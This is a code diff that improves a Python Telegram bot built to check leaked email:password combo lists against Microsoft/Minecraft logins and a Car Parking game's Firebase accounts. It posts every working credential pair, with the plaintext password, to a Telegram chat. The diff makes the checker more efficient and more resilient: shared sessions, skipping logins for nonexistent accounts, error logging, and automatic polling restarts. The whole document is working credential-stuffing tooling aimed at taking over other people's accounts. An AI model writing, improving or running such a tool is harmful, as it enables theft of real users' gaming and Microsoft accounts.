@@ -1,6 +1,7 @@
 # encoding: utf-8
 import os
 import re
+import time
 import threading
 from datetime import datetime
 from concurrent.futures import ThreadPoolExecutor, as_completed
@@ -9,7 +10,7 @@ import requests
 import telebot
 import urllib3
 
-urllib3.disable_warnings()
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 DEFAULT_BOT_TOKEN = ""
 
@@ -78,7 +79,7 @@ def parse_combos_from_text(content: str):
     return list(dict.fromkeys(combos))
 
 
-def check_microsoft(email: str):
+def check_microsoft(email: str, http: requests.Session):
     try:
         payload = {
             "username": email,
@@ -87,7 +88,7 @@ def check_microsoft(email: str):
             "checkPhones": "false",
             "isFidoUser": "false",
         }
-        r = requests.post(
+        r = http.post(
             MS_CHECK_URL,
             json=payload,
             headers=MS_HEADERS,
@@ -114,7 +115,7 @@ def check_microsoft(email: str):
             "domain_type": data.get("DomainType", "N/A"),
         }
         if if_exists in (0, 6, 4, 5):
-            return ("HIT", info)
+            return ("EXISTS", info)
         return ("BAD", None)
     except Exception as e:
         log_err("MS_CHECK_EXC", email, str(e))
@@ -157,7 +158,7 @@ def ms_oauth_login(email: str, password: str):
         urlpost = "https://login.live.com/ppsecure/post.srf"
         m_post = re.search(r"urlPost\s*[:=]\s*['\"]([^'\"]+)['\"]", html)
         if m_post:
-            urlpost = m_post.group(1)
+            urlpost = m_post.group(1).replace("\\u0026", "&").replace("&amp;", "&")
 
         login_data = {
             "login": email,
@@ -211,9 +212,11 @@ def ms_oauth_login(email: str, password: str):
     except Exception as e:
         log_err("MS_OAUTH_EXC", email, str(e))
         return ("ERROR", None)
+    finally:
+        session.close()
 
 
-def get_minecraft_profile(access_token: str):
+def get_minecraft_profile(access_token: str, http: requests.Session):
     result = {
         "gamertag": "N/A",
         "uuid": "N/A",
@@ -222,7 +225,7 @@ def get_minecraft_profile(access_token: str):
         "capes": "None",
     }
     try:
-        r1 = requests.post(
+        r1 = http.post(
             "https://user.auth.xboxlive.com/user/authenticate",
             json={
                 "Properties": {
@@ -243,7 +246,7 @@ def get_minecraft_profile(access_token: str):
         xbl_token = d1["Token"]
         uhs = d1["DisplayClaims"]["xui"][0]["uhs"]
 
-        r2 = requests.post(
+        r2 = http.post(
             "https://xsts.auth.xboxlive.com/xsts/authorize",
             json={
                 "Properties": {"SandboxId": "RETAIL", "UserTokens": [xbl_token]},
@@ -257,7 +260,7 @@ def get_minecraft_profile(access_token: str):
             return result
         xsts_token = r2.json()["Token"]
 
-        r3 = requests.post(
+        r3 = http.post(
             "https://api.minecraftservices.com/authentication/login_with_xbox",
             json={"identityToken": f"XBL3.0 x={uhs};{xsts_token}"},
             timeout=TIMEOUT,
@@ -269,7 +272,7 @@ def get_minecraft_profile(access_token: str):
         if not mc_token:
             return result
 
-        r4 = requests.get(
+        r4 = http.get(
             "https://api.minecraftservices.com/minecraft/profile",
             headers={"Authorization": f"Bearer {mc_token}"},
             timeout=TIMEOUT,
@@ -288,10 +291,10 @@ def get_minecraft_profile(access_token: str):
     return result
 
 
-def get_cp_extra(id_token: str):
+def get_cp_extra(id_token: str, http: requests.Session):
     result = {"cars": 0, "created": "N/A"}
     try:
-        r = requests.post(
+        r = http.post(
             CP_INFO,
             params={"key": CP_KEY},
             json={"idToken": id_token},
@@ -305,11 +308,11 @@ def get_cp_extra(id_token: str):
                 cc = int(users[0].get("createdAt", 0))
                 if cc:
                     result["created"] = datetime.fromtimestamp(cc / 1000).strftime("%Y/%m/%d")
-    except Exception:
-        pass
+    except Exception as e:
+        log_err("CP_INFO_EXC", "info", str(e))
 
     try:
-        r = requests.post(
+        r = http.post(
             CP_CARS,
             json={"data": None},
             headers={**CP_HEADERS, "Authorization": f"Bearer {id_token}", "X-Firebase-Lite-Sdk": "1"},
@@ -318,14 +321,14 @@ def get_cp_extra(id_token: str):
         )
         if r.status_code == 200:
             result["cars"] = r.text.count("CarID")
-    except Exception:
-        pass
+    except Exception as e:
+        log_err("CP_CARS_EXC", "cars", str(e))
     return result
 
 
-def check_carparking(email: str, password: str):
+def check_carparking(email: str, password: str, http: requests.Session):
     try:
-        r = requests.post(
+        r = http.post(
             CP_VERIFY,
             params={"key": CP_KEY},
             json={
@@ -341,7 +344,7 @@ def check_carparking(email: str, password: str):
         if r.status_code == 200:
             d = r.json()
             if "idToken" in d:
-                return ("HIT", get_cp_extra(d["idToken"]))
+                return ("HIT", get_cp_extra(d["idToken"], http))
         if r.status_code == 429:
             log_err("CP_CHECK", email, "HTTP 429 Rate Limit")
             return ("ERROR", None)
@@ -359,55 +362,54 @@ def run_scan_job(chat_id: int, combos):
     def worker(combo):
         email, password = combo
         got_hit = False
+        http = requests.Session()
 
-        ms_status, ms_info = check_microsoft(email)
-        cp_status, cp_info = check_carparking(email, password)
-        mc_status, mc_token = ms_oauth_login(email, password)
+        try:
+            ms_status, _ = check_microsoft(email, http)
+            cp_status, cp_info = check_carparking(email, password, http)
 
-        if mc_status == "HIT" and mc_token:
-            got_hit = True
-            prof = get_minecraft_profile(mc_token)
-            line = f"[MC] {email}:{password} | MC={prof.get('mc_name')} | Capes={prof.get('capes')}"
-            with lock:
-                hit_lines.append(line)
-            bot.send_message(
-                chat_id,
-                f"⛏️ <b>Minecraft HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n⛏️ MC: {prof.get('mc_name')} | Capes: {prof.get('capes')}",
-            )
-
-        if cp_status == "HIT":
-            got_hit = True
-            cars = cp_info.get("cars", 0) if cp_info else 0
-            created = cp_info.get("created", "N/A") if cp_info else "N/A"
-            line = f"[CP] {email}:{password} | Cars={cars} | Created={created}"
-            with lock:
-                hit_lines.append(line)
-            bot.send_message(
-                chat_id,
-                f"🚗 <b>Car Parking HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n🚗 Cars: {cars} | 📅 {created}",
-            )
-
-        if ms_status == "HIT" and not got_hit and mc_status not in ("2FA", "LOCKED"):
-            line = f"[MS_EMAIL] {email}:{password} | HasPass={ms_info.get('has_password')} | Domain={ms_info.get('domain_type')}"
-            with lock:
-                hit_lines.append(line)
-            bot.send_message(
-                chat_id,
-                f"📧 <b>Microsoft Email Exists</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n🔍 Domain: {ms_info.get('domain_type')}",
-            )
-
-        with lock:
-            stats["checked"] += 1
-            if got_hit or ms_status == "HIT":
-                stats["hits"] += 1
-            elif mc_status == "2FA":
-                stats["twofa"] += 1
-            elif mc_status == "LOCKED":
-                stats["locked"] += 1
-            elif "ERROR" in (ms_status, cp_status, mc_status):
-                stats["errors"] += 1
+            if ms_status == "BAD":
+                mc_status, mc_token = ("BAD", None)
             else:
-                stats["bad"] += 1
+                mc_status, mc_token = ms_oauth_login(email, password)
+
+            if mc_status == "HIT" and mc_token:
+                got_hit = True
+                prof = get_minecraft_profile(mc_token, http)
+                line = f"[MC] {email}:{password} | MC={prof.get('mc_name')} | Capes={prof.get('capes')}"
+                with lock:
+                    hit_lines.append(line)
+                bot.send_message(
+                    chat_id,
+                    f"⛏️ <b>Minecraft HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n⛏️ MC: {prof.get('mc_name')} | Capes: {prof.get('capes')}",
+                )
+
+            if cp_status == "HIT":
+                got_hit = True
+                cars = cp_info.get("cars", 0) if cp_info else 0
+                created = cp_info.get("created", "N/A") if cp_info else "N/A"
+                line = f"[CP] {email}:{password} | Cars={cars} | Created={created}"
+                with lock:
+                    hit_lines.append(line)
+                bot.send_message(
+                    chat_id,
+                    f"🚗 <b>Car Parking HIT</b>\n📧 <code>{email}</code>\n🔑 <code>{password}</code>\n🚗 Cars: {cars} | 📅 {created}",
+                )
+
+            with lock:
+                stats["checked"] += 1
+                if got_hit:
+                    stats["hits"] += 1
+                elif mc_status == "2FA":
+                    stats["twofa"] += 1
+                elif mc_status == "LOCKED":
+                    stats["locked"] += 1
+                elif "ERROR" in (ms_status, cp_status, mc_status):
+                    stats["errors"] += 1
+                else:
+                    stats["bad"] += 1
+        finally:
+            http.close()
 
     with ThreadPoolExecutor(max_workers=THREADS) as ex:
         futures = [ex.submit(worker, c) for c in combos]
@@ -479,4 +481,9 @@ def handle_document(message):
 
 
 if __name__ == "__main__":
-    bot.infinity_polling(skip_pending=True)
+    while True:
+        try:
+            bot.infinity_polling(skip_pending=False, timeout=25, long_polling_timeout=20)
+        except Exception as e:
+            log_err("POLLING_EXC", "bot", str(e))
+            time.sleep(3)
